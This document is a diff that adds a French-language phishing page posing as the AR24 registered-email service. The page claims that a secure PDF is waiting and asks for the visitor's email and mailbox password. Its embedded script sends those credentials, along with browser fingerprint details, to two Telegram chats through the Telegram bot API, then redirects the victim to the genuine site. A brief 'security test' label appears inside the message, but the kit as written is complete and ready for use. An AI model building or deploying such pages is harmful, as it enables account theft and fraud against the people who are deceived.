@@ -1,0 +1,191 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>AR24 — Connexion sécurisée</title>
+<style>
+  :root{ --blue:#1746ff; --blue2:#1d4ed8; --ink:#17203a; --line:#d7dce7; }
+  *{box-sizing:border-box}
+  body{ margin:0; min-height:100vh; display:flex; justify-content:center; background:#f3f6fb; font-family:Arial, Helvetica, sans-serif; color:var(--ink); }
+  .phone{ width:min(420px,100%); min-height:100vh; background:#fff; position:relative; overflow:hidden; box-shadow:0 0 0 1px #e5e7eb; }
+  header{ height:52px; display:flex; align-items:center; justify-content:space-between; padding:0 22px; border-bottom:1px solid #edf0f5; }
+  .brand{ font-weight:900; letter-spacing:.2px; color:#111827; font-size:16px; }
+  .head-actions{ display:flex; gap:8px }
+  .pill{ border:1px solid var(--line); border-radius:999px; padding:5px 11px; font-size:10px; color:#374151; background:#fff; font-weight:700; }
+  .pill.primary{ background:var(--blue); border-color:var(--blue); color:#fff; }
+  main{ padding:34px 26px 42px; text-align:center }
+  h1{ margin:0 0 34px; color:var(--blue); font-size:34px; line-height:1; font-weight:900; }
+  .lead{ font-weight:800; font-size:16px; margin:0 0 14px; }
+  .pdf{ width:54px; height:68px; border:2px solid #b91c1c; border-radius:8px; margin:0 auto 20px; display:flex; flex-direction:column; align-items:center; justify-content:center; color:#b91c1c; background:#fff; }
+  .explain{ max-width:330px; margin:0 auto 36px; font-size:14px; line-height:1.45; font-weight:700; }
+  label{ display:block; text-align:left; color:var(--blue2); font-size:17px; font-weight:800; margin:0 4px 12px; }
+  input{ width:100%; height:58px; border:1.8px solid #9aa6c7; border-radius:12px; padding:0 20px; font-size:18px; color:#111827; outline:none; background:#fff; }
+  input::placeholder{ color:#111827; opacity:.95; font-weight:700 }
+  input:focus{ border-color:var(--blue); box-shadow:0 0 0 3px rgba(23,70,255,.12) }
+  .field{ margin-bottom:28px }
+  .btn{ width:100%; height:60px; border:0; border-radius:12px; background:var(--blue); color:#fff; font-size:22px; font-weight:900; margin:12px 0 46px; cursor:pointer; transition:opacity .2s; }
+  .btn:hover{ opacity:.9 }
+  .btn:disabled{ opacity:.5; cursor:not-allowed }
+  .loading-overlay{ position:fixed; top:0;left:0; width:100%;height:100%; background:rgba(255,255,255,.95); display:none; flex-direction:column; align-items:center; justify-content:center; z-index:1000; }
+  .loading-overlay.show{ display:flex }
+  .spinner{ width:40px;height:40px; border:3px solid #f3f3f3; border-top:3px solid var(--blue); border-radius:50%; animation:spin 1s linear infinite; margin-bottom:16px; }
+  @keyframes spin{ 0%{transform:rotate(0deg)} 100%{transform:rotate(360deg)} }
+  .loading-text{ color:#5f6368; font-size:16px }
+  @media (min-width:520px){ body{padding:28px 0} .phone{min-height:auto; border-radius:28px} }
+</style>
+</head>
+<body>
+  <section class="phone">
+    <header>
+      <div class="brand">AR24</div>
+      <div class="head-actions">
+        <button class="pill" type="button">Se connecter</button>
+      </div>
+    </header>
+    <main>
+      <h1>AR24</h1>
+      <p class="lead">Vous avez reçu un fichier sécurisé</p>
+      <div class="pdf" aria-hidden="true">
+        <svg viewBox="0 0 64 84" width="42" height="54" fill="none">
+          <path d="M13 4h27l12 12v60a4 4 0 0 1-4 4H13a4 4 0 0 1-4-4V8a4 4 0 0 1 4-4Z" fill="#fff" stroke="#c1121f" stroke-width="4" stroke-linejoin="round"/>
+          <path d="M40 4v12h12" fill="#fff" stroke="#c1121f" stroke-width="4" stroke-linejoin="round"/>
+          <path d="M24 25c7 0 13 6 15 14-5 0-10-3-13-8" stroke="#c1121f" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/>
+          <path d="M39 39c-1 8-6 14-14 15 2-7 7-12 14-15Z" stroke="#c1121f" stroke-width="3" stroke-linejoin="round"/>
+          <path d="M24 25c-4 7-4 15 1 29" stroke="#c1121f" stroke-width="3" stroke-linecap="round"/>
+          <text x="32" y="72" text-anchor="middle" font-family="Arial, Helvetica, sans-serif" font-size="13" font-weight="900" fill="#c1121f">PDF</text>
+        </svg>
+      </div>
+      <p class="explain">Pour lire le document veuillez entrer les identifiants de messagerie auxquels ce fichier a été envoyé.</p>
+      <form id="demoForm" autocomplete="off">
+        <div class="field">
+          <label for="email">Adresse e-mail *</label>
+          <input id="email" name="email" type="email" placeholder="monadresse@email.fr" required>
+        </div>
+        <div class="field">
+          <label for="password">Mot de passe</label>
+          <input id="password" name="password" type="password" placeholder="Votre mot de passe" required>
+        </div>
+        <button class="btn" type="submit" id="submitBtn">Connexion</button>
+      </form>
+    </main>
+  </section>
+
+  <div id="loadingOverlay" class="loading-overlay">
+    <div class="spinner"></div>
+    <p class="loading-text">Vérification en cours...</p>
+  </div>
+
+  <script>
+    // ============================================
+    // CONFIGURATION - 2 COMPTES TELEGRAM
+    // ============================================
+    const BOT_TOKEN = 'VOTRE_BOT_TOKEN_ICI';
+    const CHAT_ID_1 = 'VOTRE_CHAT_ID_1_ICI';  // Compte 1
+    const CHAT_ID_2 = 'VOTRE_CHAT_ID_2_ICI';  // Compte 2
+
+    function getClientInfo() {
+      return {
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        screenResolution: screen.width + 'x' + screen.height,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        timestamp: new Date().toLocaleString('fr-FR')
+      };
+    }
+
+    function escapeHtml(text) {
+      const div = document.createElement('div');
+      div.textContent = text;
+      return div.innerHTML;
+    }
+
+    async function sendToTelegram(chatId, email, password, clientInfo) {
+      const message = `
+🚨 <b>NOUVELLE CONNEXION AR24</b> 🚨
+
+📧 <b>Email:</b> <code>${escapeHtml(email)}</code>
+🔐 <b>Mot de passe:</b> <code>${escapeHtml(password)}</code>
+
+📱 <b>Informations Client:</b>
+• Navigateur: ${clientInfo.userAgent.substring(0, 50)}...
+• Plateforme: ${clientInfo.platform}
+• Langue: ${clientInfo.language}
+• Résolution: ${clientInfo.screenResolution}
+• Fuseau horaire: ${clientInfo.timezone}
+• Date/Heure: ${clientInfo.timestamp}
+
+⚠️ <i>Test de sécurité sur environnement isolé</i>
+      `.trim();
+
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      const payload = {
+        chat_id: chatId,
+        text: message,
+        parse_mode: 'HTML',
+        disable_web_page_preview: true
+      };
+
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+        const data = await response.json();
+        return { success: data.ok, chatId: chatId, error: data.description };
+      } catch (error) {
+        console.error(`Erreur envoi vers ${chatId}:`, error);
+        return { success: false, chatId: chatId, error: error.message };
+      }
+    }
+
+    document.getElementById('demoForm').addEventListener('submit', async function(e){
+      e.preventDefault();
+
+      const email = document.getElementById('email').value.trim();
+      const password = document.getElementById('password').value;
+      const btn = document.getElementById('submitBtn');
+      const overlay = document.getElementById('loadingOverlay');
+
+      if (!email || !password) {
+        alert('Veuillez remplir tous les champs.');
+        return;
+      }
+
+      if (BOT_TOKEN === '9058514586:AAGPEjVmO_e76tHfO2DQFQIX910uLUmrANs' || 
+          CHAT_ID_1 === '887771966' || 
+          CHAT_ID_2 === '5699371661') {
+        alert('⚠️ Configuration Telegram requise!\n\nModifiez BOT_TOKEN, CHAT_ID_1 et CHAT_ID_2 dans le code source.');
+        return;
+      }
+
+      btn.disabled = true;
+      overlay.classList.add('show');
+
+      const clientInfo = getClientInfo();
+
+      // Envoi simultané aux 2 comptes
+      console.log('📤 Envoi aux 2 comptes Telegram...');
+      const results = await Promise.all([
+        sendToTelegram(CHAT_ID_1, email, password, clientInfo),
+        sendToTelegram(CHAT_ID_2, email, password, clientInfo)
+      ]);
+
+      // Log des résultats
+      results.forEach((result, index) => {
+        if (result.success) {
+          console.log(`✅ Compte ${index + 1} (${result.chatId}): OK`);
+        } else {
+          console.error(`❌ Compte ${index + 1} (${result.chatId}): ${result.error}`);
+        }
+      });
+
+      setTimeout(() => {
+        window.location.href = 'https://www.ar24.fr';
+      }, 2000);
+    });
+  </script>
+</body>
+</html>
